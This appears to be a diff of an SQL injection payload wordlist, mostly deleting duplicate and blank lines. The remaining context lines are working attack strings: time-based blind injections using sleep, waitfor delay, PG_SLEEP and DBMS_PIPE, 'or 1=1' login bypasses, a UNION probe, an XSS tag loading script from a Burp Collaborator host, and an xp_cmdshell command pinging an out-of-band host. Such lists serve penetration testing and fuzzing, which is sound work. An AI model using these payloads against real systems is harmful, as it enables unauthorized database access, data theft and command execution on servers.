@@ -5,7 +5,6 @@ admin%20OR%202%2B949-949-1=0%2B0%2B0%2B1%20--%20
 admin%20OR%202%2B669-669-1=0%2B0%2B0%2B1
 admin"%20OR%202%2B764-764-1=0%2B0%2B0%2B1%20--%20
 'xor(if(now()=sysdate(),sleep(30),0))or
-
 admin@admin.com'%7C%7CDBMS_PIPE.RECEIVE_MESSAGE(CHR(98)%7C%7CCHR(98)%7C%7CCHR(98)%2C15)%7C%7C'
 orwa(select(0)from(select(sleep(15)))v)/*'%2B(select(0)from(select(sleep(15)))v)%2B'"%2B(select(0)from(select(sleep(15)))v)%2B"*/
 if(now()=sysdate()%2Csleep(15)%2C0)
@@ -17,16 +16,12 @@ admin'%7C%7CDBMS_PIPE.RECEIVE_MESSAGE(CHR(98)%7C%7CCHR(98)%7C%7CCHR(98)%2C15)%7C
 (select(0)from(select(sleep(15)))v)/*'%2B(select(0)from(select(sleep(15)))v)%2B'"%2B(select(0)from(select(sleep(15)))v)%2B"*/
 gGBw={vsCx}&firc=<
 orwa';%20waitfor%20delay%20'0:0:15'%20--%20
-if(now()=sysdate()%2Csleep(15)%2C0)
 c4aQYcql
 1%20waitfor%20delay%20'0:0:15'%20--%20
-1%20waitfor%20delay%20'0:0:15'%20--%20
-1%00%C0%A7%C0%A2%252527%252522
 0%27XOR(if(now()=sysdate(),sleep(11),0))XOR%27Z
 orwa'XOR(if(now()=sysdate()%2Csleep(15)%2C0))XOR'Z
 orwa"XOR(if(now()=sysdate()%2Csleep(15)%2C0))XOR"Z
 orwa-1"%20OR%202%2B804-804-1=0%2B0%2B0%2B1%20--%20
-(select(0)from(select(sleep(15)))v)/*'%2B(select(0)from(select(sleep(15)))v)%2B'"%2B(select(0)from(select(sleep(15)))v)%2B"*/
 %40%40KFdwo
 u]H[ww6KrA9F.x-F'%7C%7CDBMS_PIPE.RECEIVE_MESSAGE(CHR(98)%7C%7CCHR(98)%7C%7CCHR(98)%2C15)%7C%7C'
 orwa@orwa.com'%7C%7CDBMS_PIPE.RECEIVE_MESSAGE(CHR(98)%7C%7CCHR(98)%7C%7CCHR(98)%2C15)%7C%7C'
@@ -35,7 +30,6 @@ admin');%20waitfor%20delay%20'0:0:9'
 'xor(if(mid(database(),1,1)=0x41,sleep(30),0))or
 orwa')%20OR%20565=(SELECT%20565%20FROM%20PG_SLEEP(15))--
 orwa'%20OR%20227=(SELECT%20227%20FROM%20PG_SLEEP(15))--
-orwa';%20waitfor%20delay%20'0:0:15'%20--%20
 1%20AND%20(SELECT%208603%20FROM%20(SELECT(SLEEP(10)))xMdQ)
 xx49236287'%20or%208896=8896--
 1)%20OR%20ELT(2023=2023,SLEEP(5))#
@@ -46,15 +40,12 @@ orwa'%20OR%201=1--
 10%20UNION%20ALL%20SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x7176717071,0x6a70787a43525a4e7563646951517a696944624150465361476541455147435a536c775142586976,0x7176717871)-- -
 +or+sleep(0.2)%23)
 -1;%20waitfor%20delay%20'0:0:10'%20--%20
-if(now()=sysdate()%2Csleep(15)%2C0)
 Be7BtCuD'))%20OR%20335=(SELECT%20335%20FROM%20PG_SLEEP(15))--
 20PVEY5L
 orwa'"
 1;SELECT IF((8303>8302),SLEEP(13),2356)#
 orwa%27;%20waitfor%20delay%20%270:0:5%27%20--%20
 orwa%27);%20waitfor%20delay%20%270:0:6%27%20--%20 
-1%20waitfor%20delay%20'0:0:15'%20--%20
-1%00%C0%A7%C0%A2%252527%252522
 0'XOR(if(now()=sysdate()%2Csleep(15)%2C0))XOR'Z
 0"XOR(if(now()=sysdate()%2Csleep(15)%2C0))XOR"Z
 -1'%20OR%202%2B388-388-1=0%2B0%2B0%2B1%20--%20
@@ -62,8 +53,6 @@ orwa%27);%20waitfor%20delay%20%270:0:6%27%20--%20
 -1%20OR%202%2B949-949-1=0%2B0%2B0%2B1%20--%20
 -1%20OR%202%2B669-669-1=0%2B0%2B0%2B1
 -1"%20OR%202%2B764-764-1=0%2B0%2B0%2B1%20--%20
-(select(0)from(select(sleep(15)))v)/*'%2B(select(0)from(select(sleep(15)))v)%2B'"%2B(select(0)from(select(sleep(15)))v)%2B"*/
-(select(0)from(select(sleep(15)))v)/*'%2B(select(0)from(select(sleep(15)))v)%2B'"%2B(select(0)from(select(sleep(15)))v)%2B"*/
 %40%408orwa
 )%20or%20('x'='x
 %20or%201=1
@@ -346,14 +335,6 @@ t'exec master..xp_cmdshell 'nslookup www.google.com'--
 ' or ''='
 ' or 3=3
  or 3=3 --
-')) or sleep(5)='
-;waitfor delay '0:0:5'--
-);waitfor delay '0:0:5'--
-';waitfor delay '0:0:5'--
-";waitfor delay '0:0:5'--
-');waitfor delay '0:0:5'--
-");waitfor delay '0:0:5'--
-));waitfor delay '0:0:5'--
 "><script src=//xxx.burpcollaborator.net></script>
 0'XOR(if(now()=sysdate()%2Csleep(6)%2C0))XOR'Z
 ; DECLARE @command varchar(255); SELECT @command='ping xxx.burpcollaborator.net'; EXEC Master.dbo.xp_cmdshell @command; SELECT 1 as 'STEP'
